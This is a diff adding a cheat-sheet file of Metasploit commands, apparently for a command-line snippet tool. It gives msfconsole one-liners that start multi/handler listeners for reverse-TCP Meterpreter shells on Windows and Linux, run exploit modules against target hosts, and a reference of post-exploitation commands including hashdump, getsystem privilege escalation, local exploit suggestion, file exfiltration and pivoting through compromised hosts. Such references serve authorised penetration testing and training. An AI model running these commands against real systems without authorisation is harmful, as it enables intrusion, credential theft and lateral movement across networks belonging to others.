@@ -1,0 +1,48 @@
+% metasploit, msfconsole
+@ vars-common
+
+$ lhost: if [[ ! -z $attacker_ip ]]; then echo $attacker_ip; else ip -br -4 addr | awk '$1!="lo"{split($3,a,"/");print a[1]}'; fi
+$ port: echo '443 4444 9001' | tr ' ' '\n'
+
+; ---- Start / DB ----
+
+# start msfconsole quietly
+msfconsole -q
+
+# init/start the database (better search, hosts, loot)
+msfdb init
+
+; ---- One-liner handler (catch a msfvenom shell) ----
+
+# multi/handler for a staged windows meterpreter, run and exit
+msfconsole -q -x "use exploit/multi/handler; set payload windows/x64/meterpreter/reverse_tcp; set LHOST <lhost>; set LPORT <port>; set ExitOnSession false; exploit -j"
+
+# multi/handler for a staged linux meterpreter
+msfconsole -q -x "use exploit/multi/handler; set payload linux/x64/meterpreter/reverse_tcp; set LHOST <lhost>; set LPORT <port>; exploit -j"
+
+; ---- Run a specific module non-interactively ----
+
+# run an exploit module with options set from the CLI
+msfconsole -q -x "use <module>; set RHOSTS <ip>; set LHOST <lhost>; set LPORT <port>; run"
+
+; ---- In-console reference (type these at msf> ) ----
+; search type:exploit platform:windows <keyword>
+; use <module>            info            show options / show targets
+; set RHOSTS <ip>         setg LHOST <lhost>   (global, sticks across modules)
+; show payloads           set payload <payload>
+; check                   exploit -j      (background)   exploit -z (don't interact)
+; sessions -l             sessions -i <id>     sessions -u <id> (upgrade shell->meterpreter)
+; jobs -l / jobs -K       (list / kill handlers)
+
+; ---- Meterpreter (inside a session) ----
+; sysinfo  getuid  getprivs  hashdump  ps  migrate <pid>
+; getsystem            (try token/privesc to SYSTEM)
+; background           (drop to msf, keep session)
+; shell                (drop to a native shell)
+; download <f> / upload <f>     search -f <pattern>
+; portfwd add -l <lport> -p <rport> -r <ip>   (pivot a single port)
+; run post/multi/recon/local_exploit_suggester   (find local privesc)
+
+; ---- Pivoting through a session ----
+; run autoroute -s <subnet_cidr>    then use auxiliary/server/socks_proxy
+; (point proxychains at the socks port — see network/pivoting.cheat)
